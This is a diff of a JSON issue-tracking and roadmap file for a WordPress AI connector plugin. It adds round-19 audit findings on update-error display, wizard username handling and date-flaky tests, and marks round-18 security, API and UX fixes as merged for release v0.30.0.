+      "evidence": "includes/class-updater.php:1276-1315 caches only array('error' => get_error_code()) and discards the WP_Error message: the transport error text kept by 'http_error' at :1431, the retry_after of 'rate_limited' at :1443, and 'invalid_update_pin' at :1416. The Overview Updates card (includes/admin/class-admin-overview.php:164-170) then shows a red 'Check failed (http_error)', '(invalid_update_pin)' or '(no_valid_release)' badge. The Installed Plugins row (class-updater.php:1979) shows the same code. No translatable explanation is given, the wp-config constant to fix is not named, and the card does not say when the cached error expires (error_ttl() :1503-1509).",
+      "why": "An admin can't tell a timeout from a GitHub rate limit, a typo in AI_SITE_CONNECTOR_UPDATE_PIN, or a pin or soak window that simply filters out every release (which is not a failure at all).",
+      "fix": "Cache a translated message (and retry time) alongside the code, and show a human sentence per known code, naming the constant for invalid_update_pin and showing no_valid_release as neutral rather than red.",
+      "status": "running",
+      "round": 19,
+      "rank": 179,
+      "star": true,
+      "star_round": 19,
+      "lane": "asc19-admin"
+    },
+    {
+      "id": "R19UX-04",
+      "title": "Wizard: invalid username silently replaced by the suggestion; Administrator refusal not tied to its field",
+      "category": "ux",
+      "severity": "P3",
+      "effort": "S",
+      "value": 2,
+      "evidence": "includes/admin/class-admin-wizard.php:32 runs sanitize_user(..., true), so a username such as '!!!' becomes ''. create_user() then refuses it with 'invalid_username' (includes/class-user-manager.php:76-77). The kept username is '' (:42), so render_wizard() refills the field with the fresh suggestion (:189), and username_help() (:129-133) says 'The suggested name is not taken yet' with no aria-invalid. The error only appears in the top flash. A refused Administrator confirmation (:48-64) likewise only flashes: #ai_admin_confirm (:247) gets no aria-invalid or inline error, unlike the Email fix in R18UX-06.",
+      "why": "The user's typed value disappears and the field's help text says everything is fine, so the error has to be found at the top of the page (WCAG 3.3.1).",
+      "fix": "Keep the raw submitted username on refusal and, for 'invalid_username' or a handler-side Administrator refusal (empty error code with role administrator), set aria-invalid and put the error first in that field's help text.",
+      "status": "running",
+      "round": 19,
+      "rank": 180,
+      "star": true,
+      "star_round": 19,
+      "lane": "asc19-admin"
+    },
+    {
+      "id": "R19QA-01",
+      "title": "Usage-counter and rotated-name tests re-read today's date after the write (midnight flake)",
+      "category": "qa",
+      "severity": "P3",
+      "effort": "S",
+      "value": 2,
+      "evidence": "includes/class-app-password-meta.php:816 add_usage() files counters under gmdate('Y-m-d') when the flush runs, and includes/class-application-passwords.php:235 names a rotated password with wp_date('Y-m-d') when rotate() runs. The tests compute the date again afterwards and index by it: tests/phpunit/test-security-r14sec.php:135 (121 requests flushed, then $extras['usage_counters'][gmdate('Y-m-d')]), tests/integration/test-security-r14sec.php:89, tests/phpunit/test-class-usage-tracker.php:65 today() helper plus :244 and :350 (the day is taken before set_extras/add_usage, then read after), and tests/integration/test-creds-r16ux.php:27 (expects 'rotated ' . wp_date('Y-m-d') after setting the site timezone to Pacific/Kiritimati at :13, so the date rolls over at 10:00 UTC, during working hours).",
+      "why": "A run that crosses UTC midnight, or 10:00 UTC for the Kiritimati test, fails with an undefined-index or a name mismatch that has nothing to do with the change under test, so main CI goes red at random.",
+      "fix": "Assert against the single key actually present in usage_counters (or freeze time with a pre_option/filter seam), and for the rotated name match the date suffix by regex or take it from the returned item.",
+      "status": "running",
+      "round": 19,
+      "rank": 181,
+      "star": true,
+      "star_round": 19,
+      "lane": "asc19-qa"
     }
   ],
   "done": [
@@ -8486,7 +8719,7 @@
     "SEC2-02": "OPS-02",
     "SEC2-10": "OPS-01"
   },
-  "round": 18,
+  "round": 19,
   "roadmap": [
     {
       "id": "A1",
@@ -11391,170 +11624,203 @@
       "area": "Admin UI",
       "lane": "asc18-guard",
       "title": "Site guard refusals reach clients as 401 rest_not_logged_in where the connector is inactive",
-      "status": "running",
+      "status": "merged",
       "star": true,
       "round": 18,
-      "star_round": 18
+      "star_round": 18,
+      "pr": 388,
+      "sha": "69ec886"
     },
     {
       "id": "R18SEC-01",
       "area": "Security",
       "lane": "asc18-export",
       "title": "export_page_content and acf_fields skip the post-type allowlist; editors can read privacy requests",
-      "status": "running",
+      "status": "merged",
       "star": true,
       "round": 18,
-      "star_round": 18
+      "star_round": 18,
+      "pr": 389,
+      "sha": "d3e2fbe"
     },
     {
       "id": "R18SEC-02",
       "area": "Security",
       "lane": "asc18-wizard",
       "title": "Multisite: subsite admin can create network user accounts via the wizard despite no create_users",
-      "status": "running",
+      "status": "merged",
       "star": true,
       "round": 18,
-      "star_round": 18
+      "star_round": 18,
+      "pr": 390,
+      "sha": "f385f89"
     },
     {
       "id": "R18SEC-03",
       "area": "Security",
       "lane": "asc18-media",
       "title": "Media upload set_featured_image bypasses the update_content permission and snapshot/rollback",
-      "status": "running",
+      "status": "merged",
       "star": true,
       "round": 18,
-      "star_round": 18
+      "star_round": 18,
+      "pr": 384,
+      "sha": "816aa27"
     },
     {
       "id": "R18API-01",
       "area": "MCP / API",
       "lane": "asc18-export",
       "title": "recent-changes silently ignores an unparseable since and echoes it as if applied",
-      "status": "running",
+      "status": "merged",
       "star": true,
       "round": 18,
-      "star_round": 18
+      "star_round": 18,
+      "pr": 389,
+      "sha": "d3e2fbe"
     },
     {
       "id": "R18API-02",
       "area": "MCP / API",
       "lane": "asc18-mcp",
       "title": "MCP audit_target treats any id/post_id argument as the target post",
-      "status": "running",
+      "status": "merged",
       "star": true,
       "round": 18,
-      "star_round": 18
+      "star_round": 18,
+      "pr": 385,
+      "sha": "42c1f5f"
     },
     {
       "id": "R18API-03",
       "area": "MCP / API",
       "lane": "asc18-openapi",
       "title": "OpenAPI /mcp: GET/DELETE listed as 200 (always 405); POST omits text/event-stream reply",
-      "status": "running",
+      "status": "merged",
       "star": true,
       "round": 18,
-      "star_round": 18
+      "star_round": 18,
+      "pr": 383,
+      "sha": "d16cf25"
     },
     {
       "id": "R18UX-01",
       "area": "Admin UI",
       "lane": "asc18-killswitch",
       "title": "Connector kill switch is invisible in wp-admin: no status, notice or reason when disabled",
-      "status": "running",
+      "status": "merged",
       "star": true,
       "round": 18,
-      "star_round": 18
+      "star_round": 18,
+      "pr": 387,
+      "sha": "5bcd96e"
     },
     {
       "id": "R18UX-02",
       "area": "Admin UI",
       "lane": "asc18-killswitch",
       "title": "Permissions intro says 'disabling a tool here cannot grant access': logic inverted",
-      "status": "running",
+      "status": "merged",
       "star": true,
       "round": 18,
-      "star_round": 18
+      "star_round": 18,
+      "pr": 387,
+      "sha": "5bcd96e"
     },
     {
       "id": "R18UX-03",
       "area": "Admin UI",
       "lane": "asc18-adminui",
       "title": "Retention form locked by filter shows stored days in an editable input and re-applies the filter",
-      "status": "running",
+      "status": "merged",
       "star": true,
       "round": 18,
-      "star_round": 18
+      "star_round": 18,
+      "pr": 386,
+      "sha": "b31bb51"
     },
     {
       "id": "R18UX-04",
       "area": "Admin UI",
       "lane": "asc18-adminui",
       "title": "API Explorer live region is unhidden in the same tick it is filled, so first status is lost",
-      "status": "running",
+      "status": "merged",
       "star": true,
       "round": 18,
-      "star_round": 18
+      "star_round": 18,
+      "pr": 386,
+      "sha": "b31bb51"
     },
     {
       "id": "R18UX-05",
       "area": "Admin UI",
-      "lane": "asc18-adminui",
+      "lane": "asc19-creds",
       "title": "Rotate stays enabled when Application Passwords are unavailable, though Generate is disabled",
       "status": "running",
       "star": true,
-      "round": 18,
-      "star_round": 18
+      "round": 19,
+      "star_round": 19,
+      "note": "round 18 skipped it (see PR #386); moved to round 19"
     },
     {
       "id": "R18UX-06",
       "area": "Admin UI",
       "lane": "asc18-wizard",
       "title": "Setup Wizard email errors aren't tied to the Email field (no aria-invalid or inline message)",
-      "status": "running",
+      "status": "merged",
       "star": true,
       "round": 18,
-      "star_round": 18
+      "star_round": 18,
+      "pr": 390,
+      "sha": "f385f89"
     },
     {
       "id": "R18QA-01",
       "area": "CI / QA",
       "lane": "asc18-guard",
       "title": "No HTTP test that guard v3 refuses AI credential management (single request or /batch/v1)",
-      "status": "running",
+      "status": "merged",
       "star": true,
       "round": 18,
-      "star_round": 18
+      "star_round": 18,
+      "pr": 388,
+      "sha": "69ec886"
     },
     {
       "id": "R18QA-02",
       "area": "CI / QA",
       "lane": "asc18-guard",
       "title": "Site guard returns a raw WP_Error on WP 5.6, so a /batch/v1 refusal crashes with a fatal error",
-      "status": "running",
+      "status": "merged",
       "star": true,
       "round": 18,
-      "star_round": 18
+      "star_round": 18,
+      "pr": 388,
+      "sha": "69ec886"
     },
     {
       "id": "R18QA-03",
       "area": "CI / QA",
       "lane": "asc18-openapi",
       "title": "Plain-permalink glued-query fix (R17API-01) has no real-WordPress test and ignores mixed-case routes",
-      "status": "running",
+      "status": "merged",
       "star": true,
       "round": 18,
-      "star_round": 18
+      "star_round": 18,
+      "pr": 383,
+      "sha": "d16cf25"
     },
     {
       "id": "R18QA-04",
       "area": "CI / QA",
       "lane": "asc18-mcp",
       "title": "Every MCP request now rebuilds and hashes the whole tool catalog to fingerprint list_changed",
-      "status": "running",
+      "status": "merged",
       "star": true,
       "round": 18,
-      "star_round": 18
+      "star_round": 18,
+      "pr": 385,
+      "sha": "42c1f5f"
     },
     {
       "id": "R18-AUDIT",
@@ -11564,7 +11830,128 @@
       "status": "done",
       "star": true,
       "round": 18
+    },
+    {
+      "id": "R18-REL",
+      "area": "Release",
+      "lane": "",
+      "title": "Release v0.30.0",
+      "status": "merged",
+      "star": true,
+      "round": 18,
+      "pr": 391,
+      "sha": "9ef01f7",
+      "note": "tag v0.30.0 on 9ef01f7; ZIPs + sha256 + attestations verified"
+    },
+    {
+      "id": "R19-AUDIT",
+      "area": "Review",
+      "lane": "",
+      "title": "Audit v0.30.0: security, API/MCP, admin UX/a11y, QA/compat",
+      "status": "done",
+      "star": true,
+      "round": 19
+    },
+    {
+      "id": "R19SEC-01",
+      "area": "Security",
+      "lane": "asc19-cli",
+      "title": "WP-CLI --format=csv output is not formula-neutralized (CSV injection from post/link/media text)",
+      "status": "running",
+      "star": true,
+      "round": 19,
+      "star_round": 19
+    },
+    {
+      "id": "R19API-01",
+      "area": "MCP / API",
+      "lane": "asc19-cli",
+      "title": "CLI list-block-parts has no --page: R5API-18 paging never reached WP-CLI, capped at 100/type",
+      "status": "running",
+      "star": true,
+      "round": 19,
+      "star_round": 19
+    },
+    {
+      "id": "R19API-02",
+      "area": "MCP / API",
+      "lane": "asc19-api",
+      "title": "OpenAPI omits 409/413/422 that routes return (edit conflicts, upload size, idempotency)",
+      "status": "running",
+      "star": true,
+      "round": 19,
+      "star_round": 19
+    },
+    {
+      "id": "R19API-03",
+      "area": "MCP / API",
+      "lane": "asc19-api",
+      "title": "Discovery and GET /tools still advertise MCP when AI_SITE_CONNECTOR_MCP_DISABLE is set",
+      "status": "running",
+      "star": true,
+      "round": 19,
+      "star_round": 19
+    },
+    {
+      "id": "R19API-04",
+      "area": "MCP / API",
+      "lane": "asc19-api",
+      "title": "Paging aliases and pagination block skipped on mixed-case routes (R18QA-03 fixed OpenAPI only)",
+      "status": "running",
+      "star": true,
+      "round": 19,
+      "star_round": 19
+    },
+    {
+      "id": "R19UX-01",
+      "area": "Admin UI",
+      "lane": "asc19-creds",
+      "title": "Rotate on an expired password mints a new password that is already expired",
+      "status": "running",
+      "star": true,
+      "round": 19,
+      "star_round": 19
+    },
+    {
+      "id": "R19UX-02",
+      "area": "Admin UI",
+      "lane": "asc19-creds",
+      "title": "Generate form errors (expiry, IP allowlist, sites, scopes) appear only as a page flash",
+      "status": "running",
+      "star": true,
+      "round": 19,
+      "star_round": 19
+    },
+    {
+      "id": "R19UX-03",
+      "area": "Admin UI",
+      "lane": "asc19-admin",
+      "title": "Update check failures show only a raw error code; the message and retry time are dropped",
+      "status": "running",
+      "star": true,
+      "round": 19,
+      "star_round": 19
+    },
+    {
+      "id": "R19UX-04",
+      "area": "Admin UI",
+      "lane": "asc19-admin",
+      "title": "Wizard: invalid username silently replaced by the suggestion; Administrator refusal not tied to its field",
+      "status": "running",
+      "star": true,
+      "round": 19,
+      "star_round": 19
+    },
+    {
+      "id": "R19QA-01",
+      "area": "CI / QA",
+      "lane": "asc19-qa",
+      "title": "Usage-counter and rotated-name tests re-read today's date after the write (midnight flake)",
+      "status": "running",
+      "star": true,
+      "round": 19,
+      "star_round": 19
     }
   ],
-  "version": "0.29.0"
+  "version": "0.30.0"
 }
